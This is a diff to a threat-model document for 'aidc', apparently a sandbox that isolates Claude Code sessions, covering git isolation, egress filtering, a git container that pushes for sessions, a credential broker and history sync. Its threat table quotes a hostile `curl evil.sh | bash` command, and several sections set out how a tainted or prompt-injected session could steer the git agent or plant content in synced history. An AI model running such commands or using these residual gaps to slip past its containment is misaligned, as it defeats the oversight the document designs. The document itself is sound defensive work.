@@ -15,7 +15,7 @@ What aidc protects against, with mitigations:
 | Threat | Mitigation | Doc |
 |--------|------------|-----|
 | Claude modifies host files outside the mounted repo | Container filesystem isolation: only the repo is bind-mounted read-write; the rest of the container has no host visibility | `design-01-architecture.md` |
-| Claude pushes a malicious commit to GitHub | No SSH keys, no GitHub tokens, no `gh`; optional system pre-push hook as belt-and-suspenders | `design-02-git-isolation.md` |
+| Claude pushes a malicious commit to GitHub | No SSH keys, no GitHub tokens, no GitHub CLI (`gh` is aidc's stand-in); system pre-push hook and a push URL that goes nowhere as belt-and-suspenders. With a git container set up, sessions only *ask* it, and it pushes by fixed rules, in ask mode only after the user approves | `design-02-git-isolation.md`, `design-12-kubernetes.md` ("Git"), below |
 | Claude runs `curl evil.sh \| bash` | Session bridge is a Docker `internal` network — no NAT, so the only route out is dual-homed squid, which blocks known-bad domains (URLhaus, HaGeZi-TIF) + Quad9 DNS upstream + state-actor TLD policy | `design-04-proxy-stack.md`, NET-14 |
 | Claude destroys / spies on host Docker | DinD instead of host socket mount; inner daemon is fully scoped to the outer container | `design-03-docker-isolation.md` |
 | Claude persists malware in a container image | Container is ephemeral — `aidc kill` destroys everything; next `aidc create` starts clean | `design-01-architecture.md`, this doc |
@@ -165,7 +165,7 @@ token for it. The token is the session's to use, so it is readable inside the se
 Claude, and by anything that runs commands there. It is kept out of everything else: the command
 line that delivers it (it goes in on standard input), the audit log, every tool result, the
 session's audit directory and `.claude.json`. The orchestrator decides what the token can reach
-and for how long; aidc only carries it. The server's host is `metallm.callback_url`, never the
+and for how long; aidc only carries it. The server's host is `orchestrator.callback_url`, never the
 caller's choice, and the session's egress policy still decides whether the session can reach it.
 
 ### A repo configuring its own sandbox (SEC-09)
@@ -178,6 +178,87 @@ The rest (`egress: direct`, `networks`, `ports`, `egress_tcp`, `dns_servers`, `a
 softer `taint_response`) is listed by `aidc create` and ignored unless the operator passes
 `--trust-repo-config`. **Mitigation for the operator:** read that list before passing the
 flag; put settings you want in your own `~/.config/aidc/config.yaml`.
+
+### The git container: what a session can ask it to do (K8S-04, K8S-24)
+
+With `aidc git setup` (either backend) one trusted container per user holds the GitHub login and
+pushes and opens PRs for sessions. Sessions still cannot push: they write request files, and the
+container acts on them by gitctl's fixed verbs and rules (fast-forward only, never main, master,
+develop or the default branch, merge commits only, no AI attribution in commits or PR text), in
+ask mode only after the user approves what they were shown (the repo and the exact commit). The
+login is readable only by its credential user; the container's own agent, which reads text
+sessions wrote, runs git with no credential and reaches the login only through gitctl. git never
+runs with the login in a repo anyone else can write: commits cross as bundles into private
+copies. Its network reaches public addresses only. What remains, by design or not yet closed:
+
+- **What a session asks for is code it wrote.** A pushed branch is the session's work; gitctl
+  scans commit messages, authors and the lines each commit adds for attribution (in files, by
+  shape: an attribution trailer or a "Generated with" footer line, so a file may state the
+  no-attribution policy), nothing else about the code. Review the PR before merging; in `rules` mode nothing waits for you.
+- **The git agent is not a boundary.** Its allow list and instructions are courtesies; it can run
+  gitctl itself (and reach gitcred through sudo directly), so a session that talks it into acting
+  gets what gitctl's rules allow, no more: only repos you added, and "added" is a list written
+  only from your machine by `aidc repo add|remove` (on Kubernetes the `git-repos` ConfigMap, on
+  Docker `~/.config/aidc/git-added/repos`), mounted read-only in the git container; no pod there
+  holds an API token. gitrun copies no repo off that list and `has-copy`, which gitcred asks
+  before every gh call on a repo, answers no for one, so the agent's own `gitctl clone`, `adopt`
+  or a direct `sudo -u gitrun gitctl.sh add-copy` adds nothing. On Docker the list sits in your
+  `~/.config/aidc`, so a session whose workspace covers that folder could change it, as it could
+  the token file beside it. And
+  on Docker the user's uid (`gitwc`) only for fetch, tidy and unpushed on a mounted working copy.
+  Only its instructions stop it approving a request without asking you. What it changed on
+  GitHub is recorded where it cannot change it (`aidc git log`: each push, PR, merge, comment,
+  branch delete and protection, with the request that asked or "direct"), so an action you never
+  asked for shows there.
+- **Session-written config in a working copy** can still steer the agent's own git (code as the
+  agent's uid, or on Docker as the user's uid through `gitwc`), with the container's public-only
+  egress and no login. Filters, hooks and fsmonitor are pinned off where gitctl runs git there.
+- **A session's name in a request is self-reported;** every mode decision is keyed by a token only
+  that session holds: a request without its session's registered token always waits for you, so a
+  session can be held to `ask` under your `rules` and gains nothing by leaving its token out.
+- **Branch protection is GitHub's backstop.** `aidc git protect` offers a ruleset; a fine-grained
+  token without admin scope limits what a mistake can reach.
+
+### Claude logins in a cluster: the account broker (K8S-16, K8S-17)
+
+A cluster user's Claude accounts are held by their account broker, one pod in their namespace
+(docs/design-12-kubernetes.md, "Claude: logins, account switching, history"). What holds:
+
+- The long-lived part of each login (the refresh token) is on a claim only the broker's pod
+  mounts. A session receives the active account's access token only, which it could use until
+  it expires (hours) anyway; a session that copies it gains nothing it did not have.
+- A session mounts only its own folder of `claude-config` (its Claude config dir); it cannot
+  read or write another session's credentials, and what it writes there (its usage report, a
+  rate limit) can only move the user's own accounts along their own cycle.
+- The broker reaches no cluster API (no token) and nothing inside the cluster; it may reach
+  public addresses on 443 and Quad9, where Claude's login and renewal go. Nothing may connect to
+  it. Every login and renewal is Claude Code's own, run in it.
+
+What it does not: the broker mounts every session's Claude config dir, so whoever controls the
+broker's pod (a compromised Claude Code release, say) can read every session's Claude state and
+every account's login. That is the same trust a laptop gives the Claude Code it runs.
+
+### One Claude history across the cluster and your machines (K8S-18)
+
+`aidc sync` carries a cluster user's Claude state between the cluster and their own machines
+with Syncthing (docs/design-12-kubernetes.md, "One history per repo"). What holds:
+
+- The Claude files a Claude loads and that can run code or steer it, `CLAUDE.md`, `rules/`,
+  `skills/`, `agents/`, `commands/`, `keybindings.json`, `settings.json` and the status line,
+  go from the user's machines to the cluster only: a Send Only folder on the machine, a Receive
+  Only one in the cluster, mounted read-only in sessions; settings by `aidc sync push-settings`.
+  A session, prompt-injected or tainted, cannot write one that reaches a machine.
+- The Syncthing pod reaches only the machines in `sync.peers`, at their private addresses, and
+  takes no connections; no discovery or relay servers.
+- Symlinks inside a synced conversation folder are removed where a session or the machine's
+  hook starts (they would point at whatever that path is on the receiving machine).
+
+What it does not: `projects/` (each repo's transcripts and memory) still flows both ways. A
+session can write a conversation or a memory file that the user's machine then has, and a Claude
+there that resumes that conversation, or reads that memory, reads what the session wrote. That is
+the history being shared, which is what K8S-18 asks for; treat a cluster conversation's content
+as the cluster session's, as you would its replies. A tainted session's history is synced like
+any other.
 
 ### Host network position attacks
 
